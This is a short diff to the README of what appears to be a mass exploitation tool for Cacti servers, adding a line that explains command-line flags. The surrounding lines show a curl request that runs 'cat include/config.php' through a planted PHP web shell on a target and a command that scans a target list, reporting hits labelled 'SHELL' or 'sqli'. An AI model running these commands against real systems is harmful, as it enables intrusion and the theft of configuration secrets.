@@ -88,6 +88,8 @@ curl 'https://target/cacti/4h2s_xxxx.php?c=cat%20include/config.php'
 python mass.py -L targets.txt -T 16 -o hits.txt --only-vuln
 ```
 
+`-S /cacti` appends a path to every host, `--timeout` shortens the connect wait, `-L -` reads stdin.
+
 One verdict line per target, colour coded: `SHELL`, `sqli`, `no prv`, `guest off`, `not cacti`, `down`, `error`. Hits are printed last and appended to `-o`. `--only-vuln` keeps the output to hits only.
 
 ## Exit codes
